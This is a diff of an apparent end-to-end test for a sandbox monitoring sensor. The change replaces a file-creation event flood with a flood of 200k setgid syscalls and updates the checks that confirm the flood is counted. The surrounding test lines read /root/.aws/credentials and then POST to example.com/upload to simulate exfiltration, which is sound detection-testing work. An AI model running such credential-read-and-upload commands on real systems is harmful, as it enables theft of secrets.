@@ -10,7 +10,7 @@
 #   fake private-key banner on the console  -> key body redacted
 #   secret in a terminal window title (OSC) -> token redacted
 #   run that tries to turn monitoring off   -> refused by the host policy floor
-#   event flood (30k file creates)          -> counted (sensor.lost), sensor.health
+#   event flood (200k audited syscalls)     -> counted (sensor.lost), sensor.health
 #   32-bit (i386) binary                    -> cannot run (no IA32 emulation)
 # The kernel-sensor cases (killing the relay, io_uring, user namespaces) are
 # in proc-e2e.sh.
@@ -53,14 +53,13 @@ sleep 8   # let the workload's probes finish
 # Credential read, then an upload to a destination on the internet.
 "$BIN" exec "$NAME" -- cat /root/.aws/credentials >/dev/null
 "$BIN" exec "$NAME" -- wget -q -T 5 -O /dev/null --post-data=x http://example.com/upload || true
-# Flood: 30k file creates on the virtiofs /agent share in a few seconds, far
-# above the per-source rate (each is an fs.create record from the VMM).
+# Flood: 200k audited syscalls (setgid to the same gid) in a few seconds, far
+# above the per-source rate: each becomes a proc.priv event.
 "$BIN" exec "$NAME" -- python3 -c '
 import os, time
-os.makedirs("/agent/flood", exist_ok=True)
-t = time.time()
-for i in range(30000):
-    open("/agent/flood/f%d" % i, "w").close()
+g = os.getgid(); t = time.time()
+for _ in range(200000):
+    os.setgid(g)
 print("flood_secs=%.2f" % (time.time() - t))' || true
 # 32-bit syscalls: a 45-byte i386 ELF that only calls exit(0) via int 0x80.
 "$BIN" exec "$NAME" -- python3 -c '
@@ -120,8 +119,8 @@ for name, sub in [("activity directory", "activity"), ("supervisor logs", "logs"
     need(not hits, f"key body, window-title token and AWS key absent from the {name} {hits}")
 off_log = open("/tmp/evasion-off.log").read()
 lost = [e for e in ev if e["kind"] == "sensor.lost"]
-need(any(e.get("source") == "host" and "fs" in (e.get("rate_limited") or {}) for e in lost)
-     or any(e.get("source") == "fs" for e in lost),
+need(any(e.get("source") == "host" and "proc" in (e.get("rate_limited") or {}) for e in lost)
+     or any(e.get("source") == "proc" for e in lost),
      f"flood is counted, not silently lost ({[{k: e.get(k) for k in ('source','rate_limited','count')} for e in lost][:3]})")
 need("sensor.health" in offline, "flood -> sensor.health finding")
 need(i386_rc != 0, f"a 32-bit (i386) binary cannot run (exit {i386_rc})")
